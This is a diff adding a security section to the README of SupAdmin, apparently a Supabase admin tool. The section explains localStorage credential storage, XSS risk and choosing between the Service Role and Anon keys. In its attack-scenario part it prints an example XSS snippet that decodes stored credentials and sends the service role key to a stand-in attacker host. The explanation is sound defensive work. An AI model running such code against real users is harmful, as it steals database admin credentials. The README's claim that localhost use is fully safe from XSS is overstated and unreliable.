@@ -42,7 +42,274 @@ SupAdmin automatically detects your network type (IPv4/IPv6) and recommends the 
 
 ## Security
 
-All credentials are stored client-side only:
-- localStorage (if "Remember Me" is checked)
-- Session storage (temporary)
-- Never sent to any server except your Supabase instance
+### Local-First Architecture
+
+SupAdmin uses a **zero-knowledge, local-first security model**:
+
+- All credentials stored in browser `localStorage` (base64 encoded)
+- Keys never sent to any server except your Supabase instance
+- No backend server involved in credential management
+- Complete data privacy and ownership
+
+### Understanding XSS Risk
+
+The primary security consideration is **Cross-Site Scripting (XSS)** attacks:
+
+**What is XSS?**
+- Malicious JavaScript executing in your browser
+- Can read `localStorage` and steal credentials
+- Possible through compromised dependencies, browser extensions, or domain compromise
+
+**Risk by Environment:**
+
+#### ✅ Localhost/Local Development (SAFE)
+
+- **Service Role Key: Recommended and Safe**
+- You control all code running in your browser
+- No untrusted scripts can execute
+- This is the **intended use case** for SupAdmin
+
+#### ⚠️ Public/Hosted Deployment (REQUIRES CAUTION)
+
+If deploying to a public domain:
+
+- **Use Anon Key + User Authentication only**
+- Never use Service Role key
+- Ensure domain security and review all dependencies
+- Consider XSS attack surface
+
+### Authentication Modes
+
+#### Service Role Key (Local Admin)
+
+```
+Mode: Service Role
+Authentication: Not required
+Access Level: Full (bypasses RLS)
+Security: ✅ Safe on localhost | ⚠️ Never on public domains
+Use Case: Database administration, local development
+```
+
+**When to use:**
+- Local development environment
+- Database administration tasks
+- Trusted local network only
+
+#### Anon Key + User Auth (Multi-User)
+
+```
+Mode: Anon Key
+Authentication: Email/Password required
+Access Level: RLS-protected, user-scoped
+Security: ✅ Safe for public deployment
+Use Case: End-user applications, hosted deployments
+```
+
+**When to use:**
+- Public website hosting
+- Multi-tenant applications
+- Production environments
+
+### Best Practices
+
+✅ **Do:**
+- Use Service Role key locally for full admin capabilities
+- Use Anon key + auth for public deployments
+- Regularly rotate API keys
+- Review browser extensions and dependencies
+- Monitor Supabase project activity
+
+❌ **Don't:**
+- Never commit API keys to version control
+- Never deploy Service Role keys to public domains
+- Don't use untrusted browser extensions when accessing sensitive data
+- Don't share credentials across untrusted networks
+
+### Why This Model?
+
+Traditional SaaS tools require you to **trust them** with your database credentials. SupAdmin's local-first approach means:
+
+- **Zero Trust Required**: We never see your credentials
+- **Complete Privacy**: All data stays on your machine
+- **No Vendor Lock-in**: Your credentials, your control
+- **Transparent Security**: Open source, auditable code
+
+The "risk" isn't the Service Role key itself - it's **where you use it**. On localhost, you control the environment. On a public domain, you increase the XSS attack surface.
+
+---
+
+## Security Deep Dive: Understanding the XSS Threat
+
+This section explains **why** storing a Service Role key on a public domain is dangerous, and **why** localhost use is safe.
+
+### The Threat: Cross-Site Scripting (XSS)
+
+**Cross-Site Scripting (XSS)** is when malicious JavaScript code executes in your browser without your knowledge. Once an attacker's script runs in your browser, it has the same permissions as your legitimate code - including access to `localStorage`.
+
+### The Attack Scenario: Public Deployment
+
+Imagine you deploy SupAdmin to a public URL like `https://admin.yourcompany.com` and use your **Service Role key**:
+
+#### Step 1: The Compromise
+Your site gets compromised through one of these vectors:
+- **Compromised npm Package**: A dependency you installed contains malicious code
+- **CDN Hijack**: A third-party script host (fonts, analytics) is compromised
+- **Supply Chain Attack**: A build tool or package is backdoored
+- **Browser Extension**: A malicious extension injects code into your page
+- **Domain Takeover**: An expired subdomain is registered by an attacker
+
+#### Step 2: The Code Injection
+The attacker's JavaScript executes in your browser:
+```javascript
+// Malicious script now running in your browser
+const credentials = localStorage.getItem('supabase-credentials');
+const serviceRoleKey = JSON.parse(atob(credentials)).serviceRoleKey;
+
+// Send to attacker's server
+fetch('https://attacker.com/steal', {
+  method: 'POST',
+  body: JSON.stringify({ key: serviceRoleKey, url: window.location.href })
+});
+```
+
+#### Step 3: Total Database Compromise ("God Mode")
+With your Service Role key, the attacker now has:
+
+✅ **Full Read Access**: Read ALL data from ALL tables (bypasses RLS)
+✅ **Full Write Access**: Insert, update, or delete ANY data
+✅ **Schema Control**: Drop tables, modify columns, change permissions
+✅ **Function Execution**: Call any database function with admin privileges
+✅ **Data Exfiltration**: Download your entire database
+✅ **Permanent Damage**: Delete everything or corrupt data irreversibly
+
+**This is "God Mode" - complete and unrestricted database access.**
+
+#### Real-World Impact
+- **Customer data stolen**: Names, emails, passwords, payment info
+- **Database wiped**: All tables dropped, backup required
+- **Backdoors installed**: Malicious functions or triggers persist
+- **Compliance violations**: GDPR, HIPAA, SOC2 breaches
+- **Business shutdown**: Recovery time, customer trust lost
+
+### Why Localhost is Safe
+
+When you run SupAdmin on `http://localhost:3030`:
+
+#### ✅ You Control All Code
+- Every file is on your machine
+- You review dependencies before installing
+- No remote code execution without your knowledge
+- Browser extensions only affect pages you visit
+
+#### ✅ Network Isolation
+- Localhost is not accessible from the internet
+- Attackers cannot inject scripts remotely
+- XSS attacks require physical access to your machine
+- Domain compromise is impossible (no domain!)
+
+#### ✅ Development Environment
+- You're actively developing/debugging
+- You notice unusual behavior immediately
+- Dependencies are version-locked and reviewed
+- Malicious packages are caught before deployment
+
+### The Technical Details
+
+#### Why localStorage?
+SupAdmin uses `localStorage` for a **zero-knowledge architecture**:
+- Your keys never touch our servers
+- Complete privacy and data ownership
+- No backend to compromise or trust
+- Fully transparent and auditable
+
+The trade-off is **you must secure your environment**. This is acceptable on localhost (trusted), but dangerous on public domains (untrusted).
+
+#### Base64 is NOT Encryption
+Credentials are stored as base64-encoded JSON:
+```javascript
+// localStorage['supabase-credentials']
+btoa(JSON.stringify({ url: '...', serviceRoleKey: 'eyJ...' }))
+```
+
+**Important**: Base64 is encoding, NOT encryption. Any JavaScript can decode it:
+```javascript
+atob(localStorage.getItem('supabase-credentials'))
+```
+
+This is intentional - we're not trying to hide from malicious scripts (impossible), we're trying to keep keys **on your machine** instead of our servers.
+
+### The Safe Alternative: Anon Key + RLS
+
+For public deployments, use **Anon Key with User Authentication**:
+
+#### How It Works
+1. User logs in with email/password
+2. Supabase issues a JWT token (short-lived, user-specific)
+3. All queries are RLS-protected (user can only see their data)
+4. Even if XSS steals the token, attacker only gets **that user's data**
+
+#### Limited Blast Radius
+If compromised via XSS:
+- ❌ Attacker cannot access other users' data
+- ❌ Attacker cannot drop tables or modify schema
+- ❌ Attacker's access expires when JWT expires (typically 1 hour)
+- ✅ Damage is limited to one user account
+
+### Decision Framework
+
+Use this flowchart to decide:
+
+```
+Are you running on localhost?
+├─ YES → Service Role Key ✅ SAFE (full admin access)
+└─ NO → Is it a public URL?
+    ├─ YES → Anon Key + User Auth ✅ SAFE (RLS-protected)
+    └─ NO → Private network with trusted users?
+        ├─ YES → Evaluate risk carefully ⚠️
+        └─ NO → Service Role Key ❌ DANGEROUS
+```
+
+### Common Misconceptions
+
+#### ❌ "But I'm using HTTPS"
+HTTPS protects data **in transit** (network), not **at rest** (localStorage) or **in use** (browser). XSS happens inside the browser, after HTTPS decryption.
+
+#### ❌ "But I only use trusted dependencies"
+Supply chain attacks are increasingly common. Even trusted packages can be compromised (e.g., event-stream, ua-parser-js incidents).
+
+#### ❌ "But I'll be careful"
+XSS prevention requires **perfect execution** - one mistake, one compromised dependency, one vulnerable browser extension = total compromise.
+
+#### ❌ "But my site is small/private"
+Automated scanners don't care about size. Bots continuously scan for vulnerabilities. If exposed to the internet, assume it will be found.
+
+### Recommendations
+
+#### For Database Administrators
+✅ Run SupAdmin locally with Service Role key
+✅ Access your admin panel via `http://localhost:3030`
+✅ Use SSH tunnels or VPNs if remote access needed
+✅ Never deploy admin tools to public domains
+
+#### For End-User Applications
+✅ Deploy with Anon Key only
+✅ Require user authentication (email/password)
+✅ Implement RLS policies for all tables
+✅ Monitor for unusual access patterns
+
+#### For Team Environments
+✅ Self-host on private network with access controls
+✅ Use VPN or zero-trust network access
+✅ Implement IP whitelisting and 2FA
+✅ Audit all dependencies and update regularly
+
+### Summary
+
+The danger isn't the Service Role key itself - it's **the combination of**:
+1. **Powerful key** (Service Role = God Mode)
+2. **Vulnerable storage** (localStorage = readable by any script)
+3. **Untrusted environment** (public domain = attack surface)
+
+**Localhost eliminates #3**, making the architecture safe. **Anon Key + RLS eliminates #1**, limiting damage if compromised.
+
+Choose your deployment model based on your threat model. For admin tools, **localhost is the right choice**.
